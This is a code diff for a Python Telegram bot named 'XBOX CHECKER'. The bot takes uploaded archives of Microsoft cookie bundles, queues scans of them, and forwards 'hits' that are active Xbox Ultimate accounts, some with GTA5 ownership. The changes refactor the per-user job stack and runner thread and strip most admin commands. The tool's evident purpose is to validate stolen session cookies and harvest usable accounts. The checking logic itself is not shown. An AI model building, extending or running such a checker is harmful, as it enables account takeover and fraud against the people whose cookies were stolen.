-    print(f"[workers] started {CONTAINERS} global workers")
-
+# ---- stack + automatic runner ----
 def add_to_stack(uid, job):
-    with state_lock:
-        st = user_state.setdefault(uid, {"msgs": [], "stack": [], "running": False, "current": None})
-        if len(st["stack"]) >= MAX_STACK:
-            return False, len(st["stack"])
-        st["stack"].append(job)
-        st["running"] = True
-        return True, len(st["stack"])
+    st = user_state.setdefault(uid, {"stack": [], "running": False})
+    if len(st["stack"]) >= MAX_STACK:
+        return False, len(st["stack"])
+    st["stack"].append(job)
+    return True, len(st["stack"])
 
 def kick_runner(uid):
-    pushed = 0
-    while True:
-        job = None
-        with state_lock:
-            st = user_state.get(uid)
-            if not st or not st["stack"]:
-                break
-            job = st["stack"].pop(0)
-        if job:
-            job_queue.put(job)
-            pushed += 1
-    refresh_running(uid)
-    if pushed:
-        save_state()
-    return pushed
+    st = user_state.setdefault(uid, {"stack": [], "running": False})
+    with state_lock:
+        if st.get("running"):
+            return
+        st["running"] = True
+
+    def _loop():
+        while True:
+            with state_lock:
+                st = user_state.get(uid)
+                if not st or not st["stack"]:
+                    st["running"] = False
+                    return
+                job = st["stack"].pop(0)
+            try:
+                process_job(uid, job)
+            except Exception:
+                traceback.print_exc()
+
+    t = threading.Thread(target=_loop, daemon=True)
+    t.start()
 
 # =========================================================================
 # ===== BOT HANDLERS ======================================================
@@ -1150,7 +904,7 @@ def kick_runner(uid):
 def _save_uploaded(message):
     uid = message.from_user.id
     chat_id = message.chat.id
-    file_obj = message.document or message.audio
+    file_obj = message.document or message.audio  # document covers zip/rar/7z/txt
     if not file_obj:
         return
     orig_name = getattr(file_obj, "file_name", "upload.bin") or "upload.bin"
@@ -1177,7 +931,6 @@ def _save_uploaded(message):
     job = {
         "uid": uid, "chat_id": chat_id, "orig_name": orig_name,
         "uploaded_path": uploaded_path, "job_dir": job_dir,
-        "stop_event": threading.Event(),
     }
     ok, pos = add_to_stack(uid, job)
     if not ok:
@@ -1187,7 +940,6 @@ def _save_uploaded(message):
         return
     bot.reply_to(message, f"📥 queued {orig_name}\nPosition: {pos}/{MAX_STACK}")
     kick_runner(uid)
-    save_state()
 
 @bot.message_handler(content_types=['document'])
 def on_document(message):
@@ -1196,164 +948,23 @@ def on_document(message):
 @bot.message_handler(commands=['start', 'help'])
 def on_start(message):
     bot.reply_to(message,
-        "🎀✨ XBOX CHECKER — BENCH IS LIT ✨🎀\n"
-        "\n"
-        "📦 Send .zip / .rar / .7z / .txt with MS cookie bundles.\n"
-        "🤖 Auto-queue · auto-scan · hits forwarded.\n"
-        "🔒 Hits: ACTIVE Ultimate + ACTIVE Ultimate with GTA5 ownership.\n"
-        "🚫 Expired never forwarded.\n"
-        "\n"
-        "🧸 Commands:\n"
-        "  🐱 /status — your stack + queue + current\n"
-        "  🐾 /queue  — queued filenames\n"
-        "  ✂️ /cancel — stop your running job\n"
-        "  🆔 /id     — your Telegram ID\n"
-        "  💗 /health — admin: workers, users, tmp size\n"
-        "  🧺 /users  — admin: per-user stack sizes\n"
-        "  🧹 /cleanup — admin: purge stale tmp dirs\n"
-        "  📄 /dump   — admin: first expired debug capture\n"
-        "  🎀 /ping   — admin: pong\n"
-        "\n"
-        f"🎚 Stack limit: {MAX_STACK} | 🧵 Workers: {CONTAINERS} | ⚡ Threads/scan: {THREADS_PER_SCAN}")
-
-@bot.message_handler(commands=['status'])
-def on_status(message):
-    uid = message.from_user.id
-    stack_len, in_queue, current = user_pending_count(uid)
-    with state_lock:
-        st = user_state.get(uid, {})
-        running = st.get("running", False)
-    bot.reply_to(message,
-        f"🐱 status\n"
-        f"stack: {stack_len}\n"
-        f"in_queue: {in_queue}\n"
-        f"running: {running}\n"
-        f"current: {current or '—'}")
-
-@bot.message_handler(commands=['queue'])
-def on_queue(message):
-    uid = message.from_user.id
-    with state_lock:
-        st = user_state.get(uid, {})
-        stack_names = [j.get("orig_name", "?") for j in st.get("stack", [])]
-    qnames = [j.get("orig_name", "?") for j in list(job_queue.queue)
-              if isinstance(j, dict) and j.get("uid") == uid]
-    names = stack_names + qnames
-    if not names:
-        bot.reply_to(message, "🐾 queue empty.")
-        return
-    body = "\n".join(f"  • {n}" for n in names[:30])
-    more = f"\n… +{len(names)-30} more" if len(names) > 30 else ""
-    bot.reply_to(message, f"🐾 queue ({len(names)}):\n{body}{more}")
-
-@bot.message_handler(commands=['cancel'])
-def on_cancel(message):
-    uid = message.from_user.id
-    with state_lock:
-        st = user_state.get(uid)
-        if not st:
-            bot.reply_to(message, "✂️ nothing to cancel.")
-            return
-        cancelled = 0
-        for j in st.get("stack", []):
-            j["stop_event"].set()
-            cancelled += 1
-        st["stack"].clear()
-        cur = st.get("current")
-    q_cancelled = 0
-    for j in list(job_queue.queue):
-        if isinstance(j, dict) and j.get("uid") == uid:
-            j["stop_event"].set()
-            q_cancelled += 1
-    refresh_running(uid)
-    save_state()
-    bot.reply_to(message, f"✂️ cancelled {cancelled} queued + {q_cancelled} in-queue" + (f" + current: {cur}" if cur else ""))
-
-@bot.message_handler(commands=['id'])
-def on_id(message):
-    bot.reply_to(message, f"🆔 {message.from_user.id}")
-
-@bot.message_handler(commands=['ping'])
-def on_ping(message):
-    if message.from_user.id != ADMIN_ID:
-        bot.reply_to(message, "🛸 pong")
-        return
-    bot.reply_to(message, "pong 🟢")
-
-@bot.message_handler(commands=['health'])
-def on_health(message):
-    if message.from_user.id != ADMIN_ID:
-        bot.reply_to(message, "🔒 admin only.")
-        return
-    qsize = job_queue.qsize()
-    total_users = len(user_state)
-    try:
-        du = sum(os.path.getsize(os.path.join(dp, f))
-                 for dp, _, fns in os.walk(TMP_ROOT) for f in fns)
-    except Exception:
-        du = 0
-    persisted = os.path.isfile(STATE_FILE)
-    bot.reply_to(message, f"💗 health\nworkers: {CONTAINERS}\nqueue: {qsize}\nusers: {total_users}\ntmp: {du//1024} KB\nstate: {'yes' if persisted else 'no'}")
-
-@bot.message_handler(commands=['users'])
-def on_users(message):
-    if message.from_user.id != ADMIN_ID:
-        bot.reply_to(message, "🔒 admin only.")
-        return
-    with state_lock:
-        items = list(user_state.items())[:50]
-    if not items:
-        bot.reply_to(message, "🧺 no users yet.")
-        return
-    lines = []
-    for uid, st in items:
-        stack_len, in_q, cur = user_pending_count(uid)
-        lines.append(f"  {uid}: stack={stack_len} q={in_q} run={st.get('running', False)} cur={cur or '—'}")
-    bot.reply_to(message, "🧺 users:\n" + "\n".join(lines))
-
-@bot.message_handler(commands=['cleanup'])
-def on_cleanup(message):
-    if message.from_user.id != ADMIN_ID:
-        bot.reply_to(message, "🔒 admin only.")
-        return
-    removed = 0
-    try:
-        for name in os.listdir(TMP_ROOT):
-            p = os.path.join(TMP_ROOT, name)
-            if name.startswith("job_") and os.path.isdir(p):
-                shutil.rmtree(p, ignore_errors=True)
-                removed += 1
-    except Exception:
-        pass
-    bot.reply_to(message, f"🧹 cleaned {removed} dirs")
-
-@bot.message_handler(commands=['dump'])
-def on_dump(message):
-    if message.from_user.id != ADMIN_ID:
-        bot.reply_to(message, "🔒 admin only.")
-        return
-    if not os.path.isfile(DEBUG_DUMP):
-        bot.reply_to(message, "📄 no debug dump yet.")
-        return
-    try:
-        with open(DEBUG_DUMP, "rb") as f:
-            bot.send_document(message.chat.id, f, caption="📄 debug_first_expired")
-    except Exception as e:
-        bot.reply_to(message, f"📄 dump failed: {type(e).__name__}")
+        "XBOX CHECKER\n"
+        "Send .zip / .rar / .7z / .txt with MS cookie bundles.\n"
+        "Auto-queue, auto-scan, hits forwarded. Expired never forwarded.\n"
+        f"Stack limit: {MAX_STACK} | Containers: {CONTAINERS} | Threads/scan: {THREADS_PER_SCAN}")
 
 @bot.message_handler(func=lambda m: True)
 def on_text(message):
-    bot.reply_to(message, "Send a file (.zip / .rar / .7z / .txt) to queue a scan. /start for commands.")
+    if message.from_user.id == ADMIN_ID and message.text and message.text.strip() == "/ping":
+        bot.reply_to(message, "pong 🟢")
+        return
+    bot.reply_to(message, "Send a file (.zip / .rar / .7z / .txt) to queue a scan.")
 
 # =========================================================================
 # ===== START =============================================================
 # =========================================================================
 def main():
     print("Xbox checker bot starting...")
-    restored = load_state()
-    if restored:
-        print(f"[recovered] {restored} pending jobs restored from disk")
-    start_workers()
     try:
         me = bot.get_me()
         print(f"checker bot: @{me.username}")
